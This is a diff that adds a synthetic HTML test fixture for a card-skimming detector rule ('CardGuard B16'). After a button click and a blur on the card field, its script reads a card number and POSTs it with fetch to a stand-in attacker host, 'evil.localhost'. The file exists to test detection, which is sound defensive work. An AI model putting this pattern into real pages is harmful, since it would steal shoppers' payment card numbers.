@@ -1,0 +1,30 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B16 (T16). Technique: exfil fired only
+     after a real blur interaction on the card field; tests blur/input
+     correlation. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T16 blur-correlated</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        document.getElementById("card").value = pan;
+        document.getElementById("card").blur();
+        const started = Date.now();
+        void fetch("http://evil.localhost:8080/t16", {
+          method: "POST",
+          mode: "no-cors",
+          body: pan,
+          headers: { "x-cardguard-channel": "t16" },
+        });
+        window.__cgSettled = { started, afterBlur: true };
+      });
+    </script>
+  </body>
+</html>
